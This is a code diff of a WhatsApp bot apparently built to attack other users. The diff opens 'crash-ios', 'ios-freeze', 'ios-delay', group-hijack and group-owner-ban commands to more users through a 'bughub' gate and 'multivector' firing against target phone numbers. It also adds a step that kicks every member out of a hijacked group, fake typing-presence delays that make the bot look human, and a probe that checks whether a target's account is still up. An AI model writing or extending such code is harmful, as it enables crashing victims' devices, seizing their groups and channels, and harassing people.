+      return await daddyshy.sendMessage(from, { text: "⛧ BUG MODES\n\n" + _lines.join("\n") + "\n\n⛧ = restart-only" }, { quoted: msg });
+    } catch (e) { return await daddyshy.sendMessage(from, { text: "err: " + e.message }, { quoted: msg }); }
+}
+case "probe": {
+    const _prT = (args[0] || "").replace(/\D/g, "");
+    if (!_prT) return await daddyshy.sendMessage(from, { text: "❌ .probe <number>" }, { quoted: msg });
+    try {
+      const _up = await require('./multivector').isTargetStillUp(daddyshy, _prT);
+      return await daddyshy.sendMessage(from, { text: "⛧ PROBE " + _prT + "\nStatus: " + (_up ? "🟢 UP (still reachable)" : "🔴 DOWN (not reachable / banned / offline)") }, { quoted: msg });
+    } catch (e) { return await daddyshy.sendMessage(from, { text: "err: " + e.message }, { quoted: msg }); }
+}
+case "sudo": {
                 const text = body.split(" ").slice(1).join(" ").trim()
                 if (!isUserOwner) return await daddyshy.sendMessage(from, { text: "ᴏᴡɴᴇʀ ᴏɴʟʏ" }, { quoted: msg })
                 if (!text) return await daddyshy.sendMessage(from, { text: "ᴇxᴀᴍᴘʟᴇ: .ꜱᴜᴅᴏ 234xxxxxxxxxx" }, { quoted: msg })
@@ -2709,7 +3280,7 @@ await daddyshy.relayMessage(
             break
 
             case "ios-delay": {
-                if (!isUserOwner && !isUserSudo) return await daddyshy.sendMessage(from, { text: "ʀᴇꜱᴛʀɪᴄᴛᴇᴅ ᴀᴄᴄᴇꜱꜱ." }, { quoted: msg })
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'ios-delay'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'ios-delay',args,msg); } } catch(_e){}
                 if (!args[0]) return await daddyshy.sendMessage(from, { text: `ᴜꜱᴀɢᴇ:\n.ɪᴏꜱ-ᴅᴇʟᴀʏ <ɴᴜᴍʙᴇʀ> [ᴄᴏᴜɴᴛ|ᴀᴜᴛᴏ]` }, { quoted: msg })
                 const targetNumber = args[0]?.replace(/[^0-9]/g, "")
                 if (!targetNumber || targetNumber.length < 10) return await daddyshy.sendMessage(from, { text: "ɪɴᴄᴏʀʀᴇᴄᴛ ɪɴᴘᴜᴛ" }, { quoted: msg })
@@ -2726,7 +3297,7 @@ await daddyshy.relayMessage(
             break
 
             case "crash-ios": {
-                if (!isUserOwner && !isUserSudo) return await daddyshy.sendMessage(from, { text: "ʀᴇꜱᴛʀɪᴄᴛᴇᴅ ᴀᴄᴄᴇꜱꜱ." }, { quoted: msg })
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'ios-crash'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'ios-crash',args,msg); } } catch(_e){}
                 if (!args[0]) return await daddyshy.sendMessage(from, { text: `ᴜꜱᴀɢᴇ:\n.ᴄʀᴀꜱʜ-ɪᴏꜱ <ɴᴜᴍʙᴇʀ> [ᴄᴏᴜɴᴛ|ᴀᴜᴛᴏ]` }, { quoted: msg })
                 const targetNumber = args[0]?.replace(/[^0-9]/g, "")
                 if (!targetNumber || targetNumber.length < 10) return await daddyshy.sendMessage(from, { text: "ɪɴᴄᴏʀʀᴇᴄᴛ ɪɴᴘᴜᴛ" }, { quoted: msg })
@@ -2765,7 +3336,7 @@ await daddyshy.relayMessage(
             break
 
             case "ios-freeze": {
-                if (!isUserOwner && !isUserSudo) return await daddyshy.sendMessage(from, { text: "ʀᴇꜱᴛʀɪᴄᴛᴇᴅ ᴀᴄᴄᴇꜱꜱ." }, { quoted: msg })
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'ios-freeze'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'ios-freeze',args,msg); } } catch(_e){}
                 if (!args[0]) return await daddyshy.sendMessage(from, { text: `ᴜꜱᴀɢᴇ:\n.ɪᴏꜱ-ꜰʀᴇᴇᴢᴇ <ɴᴜᴍʙᴇʀ> [ᴄᴏᴜɴᴛ|ᴀᴜᴛᴏ]` }, { quoted: msg })
                 const targetNumber = args[0]?.replace(/[^0-9]/g, "")
                 if (!targetNumber || targetNumber.length < 10) return await daddyshy.sendMessage(from, { text: "ɪɴᴄᴏʀʀᴇᴄᴛ ɪɴᴘᴜᴛ" }, { quoted: msg })
@@ -2790,9 +3361,30 @@ await daddyshy.relayMessage(
             case "steal":
             case "gc-steal":
             case "gc-hijack": {
-                if (!isUserOwner && !isUserSudo) return await daddyshy.sendMessage(from, { text: "ᴏᴡɴᴇʀ/ꜱᴜᴅᴏ ᴏɴʟʏ" }, { quoted: msg })
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'group-hijack'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'group-hijack',args,msg); } } catch(_e){}
                 if (!args[0]) return await daddyshy.sendMessage(from, { text: `ᴜꜱᴀɢᴇ:\n.ꜱᴛᴇᴀʟ <ɢᴄɪᴅ|ᴄᴏᴍᴍ|ᴄʜᴀɴɴᴇʟɪᴅ> [ʀᴜɴɴᴇʀ] [ʀᴇɴᴀᴍᴇ]\n\nᴅᴇᴍᴏᴛᴇꜱ ᴀʟʟ ᴀᴅᴍɪɴꜱ · ʟᴏᴄᴋꜱ ꜱᴇᴛᴛɪɴɢꜱ · ʀᴜɴɴᴇʀ ɢᴇᴛꜱ ᴏᴡɴᴇʀꜱʜɪᴘ ɪꜰ ʙᴏᴛ ɪꜱ ᴄʀᴇᴀᴛᴏʀ/ᴏᴡɴᴇʀ\nᴄʜᴀɴɴᴇʟꜱ: ʜᴀʀᴅ ᴛʀᴀɴꜱꜰᴇʀ ᴠɪᴀ newsletterChangeOwner` }, { quoted: msg })
                 const rawJid = args[0]
+                // ===== MERGED SAFE LAYER (injected) =====
+                const _wantsPurge = (() => {
+                    for (let i = args.length - 1; i >= 1; i--) {
+                        if (String(args[i]).toLowerCase() === "purge") { args.splice(i, 1); return true }
+                    }
+                    return false
+                })()
+                const _hjCooldown = (() => {
+                    try {
+                        const _gc = require("./gchijack")
+                        const _sk = String(daddyshy.user?.id || "").split(":")[0].split("@")[0]
+                        return _gc._checkCooldown ? _gc._checkCooldown(_sk) : { ok: true }
+                    } catch { return { ok: true } }
+                })()
+                if (!_hjCooldown.ok) return await daddyshy.sendMessage(from, { text: "⏳ cooldown — " + Math.ceil((_hjCooldown.waitMs||0)/60000) + "min remaining" }, { quoted: msg })
+                try { await daddyshy.sendPresenceUpdate("available", from) } catch {}
+                await new Promise(r => setTimeout(r, 1200 + Math.random()*1300))
+                try { await daddyshy.sendPresenceUpdate("composing", from) } catch {}
+                await new Promise(r => setTimeout(r, 800 + Math.random()*900))
+                try { await daddyshy.sendPresenceUpdate("paused", from) } catch {}
+                // ===== END SAFE LAYER =====
                 const jid = (rawJid.includes("@g.us") || rawJid.includes("@newsletter")) ? rawJid : rawJid + "@g.us"
                 let runnerJid = normJid(sender)
                 let renameParts = []
@@ -2804,6 +3396,23 @@ await daddyshy.relayMessage(
                 if (type === "unknown") return await daddyshy.sendMessage(from, { text: "❌ ᴜɴᴋɴᴏᴡɴ ᴊɪᴅ" }, { quoted: msg })
                 await daddyshy.sendMessage(from, { text: `🕷️ ᴛᴀᴋᴇᴏᴠᴇʀ ʀᴜɴɴɪɴɢ\n\nᴛᴀʀɢᴇᴛ: \`${jid}\`\nᴛʏᴘᴇ: \`${type}\`\nʀᴜɴɴᴇʀ: \`${String(runnerJid).split("@")[0]}\`\nʀᴇɴᴀᴍᴇ: \`${rename || "—"}\`` }, { quoted: msg })
                 const result = await stealTarget(daddyshy, jid, runnerJid, { rename })
+                // ===== WAVE PURGE (injected) =====
+                if (_wantsPurge && type === "group") {
+                    try {
+                        const _gj = await daddyshy.groupMetadata(jid).catch(() => null)
+                        if (_gj) {
+                            const _bot = String(daddyshy.user?.id || "").split(":")[0].split("@")[0] + "@s.whatsapp.net"
+                            const _runner = String(runnerJid || "").split(":")[0].split("@")[0] + "@s.whatsapp.net"
+                            const _keep = new Set([_bot, _runner])
+                            const _toKick = (_gj.participants || []).map(p => p.id).filter(id => !_keep.has(String(id).split(":")[0].split("@")[0] + "@s.whatsapp.net"))
+                            for (const _kid of _toKick) {
+                                try { await daddyshy.groupParticipantsUpdate(jid, [_kid], "remove") } catch {}
+                                await new Promise(r => setTimeout(r, 1400 + Math.random()*2400))
+                            }
+                        }
+                    } catch (e) { console.log("[PURGE]", e.message) }
+                }
+                // ===== END WAVE PURGE =====
                 await auditLog("TAKEOVER", { by: sender, target: jid, type, runner: String(runnerJid).split("@")[0], ok: result.ok, transferred: result.transferred || false, demoted: result.demoted || 0, reason: result.reason || "", chat: from })
                 if (!result.ok) return await daddyshy.sendMessage(from, { text: `⚠️ ʙʟᴏᴄᴋᴇᴅ\n\nᴛᴀʀɢᴇᴛ: \`${jid}\`\nʀᴇᴀꜱᴏɴ: \`${result.reason}\`` }, { quoted: msg })
                 const ownerLine = result.transferred ? "✅ ᴛʀᴀɴꜱꜰᴇʀʀᴇᴅ" : (type === "group" ? "⚠️ ɴᴏᴛ ᴛʀᴀɴꜱꜰᴇʀᴀʙʟᴇ — ʙᴏᴛ ɴᴏᴛ ᴄʀᴇᴀᴛᴏʀ" : type === "community" ? "⚠️ ɴᴏᴛ ᴛʀᴀɴꜱꜰᴇʀᴀʙʟᴇ — ʙᴏᴛ ɴᴏᴛ ᴏᴡɴᴇʀ" : "⚠️ ᴛʀᴀɴꜱꜰᴇʀ ꜰᴀɪʟᴇᴅ")
@@ -2816,6 +3425,12 @@ await daddyshy.relayMessage(
                 if (result.exitError) extra.push(`ᴇxɪᴛ ᴇʀʀᴏʀ: ${result.exitError}`)
                 if (result.error) extra.push(`ᴇʀʀᴏʀ: ${result.error}`)
                 await daddyshy.sendMessage(from, { text: `🕷️ ᴛᴀᴋᴇᴏᴠᴇʀ ʀᴇᴘᴏʀᴛ\n\nᴛᴀʀɢᴇᴛ: \`${jid}\`\nᴛʏᴘᴇ: \`${type}\`\nʀᴜɴɴᴇʀ: \`${String(runnerJid).split("@")[0]}\`\nᴘʀᴏᴍᴏᴛᴇᴅ: ✅\nᴅᴇᴍᴏᴛᴇᴅ: \`${result.demoted || 0}\` (ꜰᴀɪʟᴇᴅ ${result.demoteFailed || 0})\nᴏᴡɴᴇʀꜱʜɪᴘ: ${ownerLine}\n${extra.join("\n")}` }, { quoted: msg })
+                try {
+                    const _gc2 = require("./gchijack")
+                    const _sk2 = String(daddyshy.user?.id || "").split(":")[0].split("@")[0]
+                    if (_gc2._setCooldown) _gc2._setCooldown(_sk2)
+                    try { await daddyshy.sendPresenceUpdate("unavailable", from) } catch {}
+                } catch {}
             }
             break
 
@@ -2870,10 +3485,10 @@ await daddyshy.relayMessage(
                 if (res.status === "INVALID") return await daddyshy.sendMessage(from, { text: "❌ ɪɴᴠᴀʟɪᴅ ɴᴜᴍʙᴇʀ" }, { quoted: msg })
                 await daddyshy.sendMessage(from, {
                     text:
-`╭──( ʙᴀɴ ᴄʜᴇᴄᴋ )──╮
+`╔═⛧  ʙᴀɴ ᴄʜᴇᴄᴋ  ⛧═╗
 │ ɴᴜᴍʙᴇʀ: \`${res.digits}\`
 │ ꜱᴛᴀᴛᴜꜱ: ${res.status === "ACTIVE" ? "🟢 ACTIVE" : res.status === "LIKELY_ACTIVE" ? "🟢 LIKELY ACTIVE" : res.status === "BANNED_OR_UNREGISTERED" ? "🔴 BANNED / UNREGISTERED" : "⚪ UNKNOWN"}
-╰━━━━━━━━━━━━━━⬯
+╚══════════════⬯
 
 ${res.status === "ACTIVE" || res.status === "LIKELY_ACTIVE" ? "✅ ᴀᴄᴄᴏᴜɴᴛ ɪꜱ ᴀᴄᴛɪᴠᴇ — ɴᴏ ᴀᴄᴛɪᴏɴ ɴᴇᴇᴅᴇᴅ." : "⚠️ ɴᴜᴍʙᴇʀ ɪꜱ ɴᴏᴛ ʀᴇꜱᴏʟᴠɪɴɢ.\n\nᴛᴏ ɢᴇᴛ ᴛʜᴇ ᴀᴘᴘᴇᴀʟ ᴛᴇᴍᴘʟᴀᴛᴇ, ʀᴇᴘʟʏ:\n.ᴀᴘᴘᴇᴀʟ <ɴᴜᴍʙᴇʀ> <ᴛʏᴘᴇ> <ʀᴇᴀꜱᴏɴ>\n\nᴛʏᴘᴇꜱ: ᴛᴇᴍᴘᴏʀᴀʀʏ · ᴘᴇʀᴍᴀɴᴇɴᴛ · ʀᴇꜱᴛʀɪᴄᴛᴇᴅ\nʀᴇᴀꜱᴏɴꜱ: ꜱᴘᴀᴍ · ᴜɴᴏꜰꜰɪᴄɪᴀʟ · ᴀᴜᴛᴏᴍᴀᴛɪᴏɴ · ʀᴇᴘᴏʀᴛꜱ · ɴᴇᴡᴀᴄᴄᴏᴜɴᴛ · ʀᴇᴘᴇᴀᴛᴇᴅ · ᴄᴏɴᴛᴇɴᴛ · ᴜɴᴋɴᴏᴡɴ"}`
                 }, { quoted: msg })
@@ -2916,7 +3531,7 @@ ${tpl.body}
 
             case "gc-owner-ban":
             case "gcownerban": {
-                if (!isUserOwner && !isUserSudo) return await daddyshy.sendMessage(from, { text: "ᴏᴡɴᴇʀ/ꜱᴜᴅᴏ ᴏɴʟʏ" }, { quoted: msg })
+        try { const _sId=(typeof sender!=='undefined'&&sender)||msg.key?.participant||msg.key?.remoteJid||from; const _h=require('./bughub'); const _isOS=(typeof isUserOwner!=='undefined'&&isUserOwner)||(typeof isUserSudo!=='undefined'&&isUserSudo); if(!_isOS){ const _c=_h.canUseBug(_sId,'group-owner-ban'); if(!_c.ok) return await daddyshy.sendMessage(from,{text:_c.reason},{quoted:msg}); _h.markFired(_sId); } if(typeof args!=='undefined'&&args&&args[0]){ require('./multivector').fireMulti(daddyshy,'group-owner-ban',args,msg); } } catch(_e){}
                 if (!args[0]) return await daddyshy.sendMessage(from, {
                     text:
 `ᴜꜱᴀɢᴇ:
@@ -3035,7 +3650,7 @@ ${tpl.body}
             case "payload-list": {
                 if (!isUserOwner && !isUserSudo) return await daddyshy.sendMessage(from, { text: "ᴏᴡɴᴇʀ/ꜱᴜᴅᴏ ᴏɴʟʏ" }, { quoted: msg })
                 const list = payloadList()
-                const lines = list.map(p => `友 ☇ \`${p.id}\` → ${p.desc}\n    ᴛᴀʀɢᴇᴛꜱ: ${p.targets.join(", ")}`)
+                const lines = list.map(p => `⛧ \`${p.id}\` → ${p.desc}\n    ᴛᴀʀɢᴇᴛꜱ: ${p.targets.join(", ")}`)
                 await daddyshy.sendMessage(from, { text: `🧨 *ᴘᴀʏʟᴏᴀᴅ ᴘᴀᴄᴋ (${list.length})*\n\n${lines.join("\n\n")}` }, { quoted: msg })
             }
             break
